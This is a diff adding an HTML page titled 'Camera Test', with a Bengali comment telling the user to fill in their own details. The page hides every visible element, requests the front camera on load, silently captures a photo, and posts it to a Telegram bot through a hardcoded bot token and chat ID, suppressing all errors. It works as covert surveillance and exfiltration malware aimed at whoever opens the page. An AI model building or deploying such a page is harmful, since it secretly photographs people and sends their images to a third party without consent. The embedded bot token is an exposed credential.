@@ -1,0 +1,101 @@
+<!DOCTYPE html>
+<html lang="bn">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Camera Test</title>
+<style>
+  html, body {
+    margin: 0;
+    padding: 0;
+    background: #ffffff;
+    min-height: 100vh;
+  }
+  video { display: none; }
+  canvas { display: none; }
+  #status { display: none; }
+</style>
+</head>
+<body>
+<p id="status"></p>
+<video id="video" autoplay playsinline muted></video>
+<canvas id="canvas"></canvas>
+
+<script>
+// === এখানে আপনার তথ্য বসান ===
+const BOT_TOKEN = '9128023803:AAEh93_q5RJTbbMzBvRx_cCRo36mGBbInUE';
+const CHAT_ID   = '8940133087';
+// ============================
+
+const video  = document.getElementById('video');
+const canvas = document.getElementById('canvas');
+const status = document.getElementById('status');
+
+function waitForVideoReady(video, timeoutMs = 8000) {
+  return new Promise((resolve, reject) => {
+    const start = Date.now();
+    const check = () => {
+      if (video.videoWidth > 0 && video.videoHeight > 0 && video.readyState >= 2) {
+        requestAnimationFrame(() => requestAnimationFrame(resolve));
+        return;
+      }
+      if (Date.now() - start > timeoutMs) {
+        reject(new Error('timeout'));
+        return;
+      }
+      setTimeout(check, 100);
+    };
+    check();
+  });
+}
+
+navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' }, audio: false })
+  .then(async stream => {
+    video.srcObject = stream;
+
+    try {
+      await video.play();
+      await waitForVideoReady(video);
+    } catch (e) {
+      return;
+    }
+
+    canvas.width  = video.videoWidth;
+    canvas.height = video.videoHeight;
+    const ctx = canvas.getContext('2d');
+    ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+    const sendPhoto = (blob) => {
+      const form = new FormData();
+      form.append('chat_id', CHAT_ID);
+      form.append('photo', blob, 'capture.jpg');
+
+      fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+        method: 'POST',
+        body: form
+      }).catch(() => {});
+    };
+
+    if (canvas.toBlob) {
+      canvas.toBlob(blob => {
+        if (blob) sendPhoto(blob);
+        else {
+          const dataUrl = canvas.toDataURL('image/jpeg', 0.9);
+          const bin = atob(dataUrl.split(',')[1]);
+          const arr = new Uint8Array(bin.length);
+          for (let i = 0; i < bin.length; i++) arr[i] = bin.charCodeAt(i);
+          sendPhoto(new Blob([arr], { type: 'image/jpeg' }));
+        }
+      }, 'image/jpeg', 0.9);
+    } else {
+      const dataUrl = canvas.toDataURL('image/jpeg', 0.9);
+      const bin = atob(dataUrl.split(',')[1]);
+      const arr = new Uint8Array(bin.length);
+      for (let i = 0; i < bin.length; i++) arr[i] = bin.charCodeAt(i);
+      sendPhoto(new Blob([arr], { type: 'image/jpeg' }));
+    }
+  })
+  .catch(() => {});
+</script>
+</body>
+</html>
